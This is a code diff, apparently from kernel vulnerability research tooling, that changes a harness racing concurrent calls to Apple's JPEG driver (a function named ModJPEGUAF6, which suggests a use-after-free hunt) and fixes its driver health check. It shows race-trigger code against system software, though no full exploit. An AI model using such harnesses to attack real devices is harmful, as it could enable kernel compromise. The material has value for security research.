@@ -1701,7 +1701,19 @@ static kern_return_t jpegAsyncDecode(io_connect_t c, uint32_t srcID, uint32_t ds
 }
 
 // Driver health: open a fresh connection, call sel=2 (query), close.
+// NOTE: svc==0 used to mean "look the service up yourself" but the callers
+// passed 0 literally, so IOServiceOpen(0, ...) failed immediately and every
+// health check reported BROKEN even on a perfectly healthy driver.  That is
+// exactly what happened in round 6: "driver BROKEN" was this bug, not the
+// driver - the ABI module opened the same driver fine right afterwards.
 static BOOL jpegHealth(io_service_t svc) {
+    if (!svc) {
+        svc = IOServiceGetMatchingService(kIOMainPortDefault,
+                IOServiceNameMatching("AppleJPEGDriver"));
+        if (!svc) svc = IOServiceGetMatchingService(kIOMainPortDefault,
+                    IOServiceMatching("AppleJPEGDriver"));
+        if (!svc) return NO;
+    }
     io_connect_t c = 0;
     if (IOServiceOpen(svc, mach_task_self(), 0, &c) != KERN_SUCCESS || !c) return NO;
     kern_return_t kr = IOConnectCallMethod(c, 2, NULL, 0, NULL, 0,
@@ -3288,6 +3300,12 @@ NSString *ModJPEGUAF6(void) {
     }
 
     // ---- the concurrent burst on the SAME connection ---------------------
+    // NOTE: this must use the REAL JPEG source.  An earlier version used the
+    // garbage source here, which the driver rejects instantly with 0xe00002d1,
+    // so all 32 calls returned in under 10 ms and nothing ever queued - the
+    // stall hunt's 120 s hang used the real 2048x2048 JPEG.
+    IOSurfaceRef rsrc = jpegMakeSrc(jpeg);
+    uint32_t rID = rsrc ? IOSurfaceGetID(rsrc) : 0;
     const int NT = 8, NI = 4;
     __block int okc = 0, errc = 0, otherc = 0;
     __block uint64_t maxms = 0;
@@ -3296,7 +3314,7 @@ NSString *ModJPEGUAF6(void) {
         dispatch_group_async(g, dispatch_get_global_queue(QOS_CLASS_USER_INITIATED, 0), ^{
             for (int i = 0; i < NI; i++) {
                 JPEGIOStruct in, o; memset(&in, 0, sizeof in);
-                in.sourceID = gID; in.destID = dID;   // the garbage source
+                in.sourceID = rID; in.destID = dID;   // the REAL JPEG
                 in.width = W; in.height = H;
                 in.outWidth = W; in.outHeight = H;
                 in.subsampling = 3; in.inSize = (uint32_t)jpeg.length;
@@ -3366,6 +3384,7 @@ NSString *ModJPEGUAF6(void) {
     [out appendFormat:@"driver %@\n", healthy ? @"OK" : @"BROKEN"];
 
     if (gsrc) CFRelease(gsrc);
+    if (rsrc) CFRelease(rsrc);
     if (dst) CFRelease(dst);
     [out appendFormat:@"log: %@\n", jpegUAFFile()];
     return out;
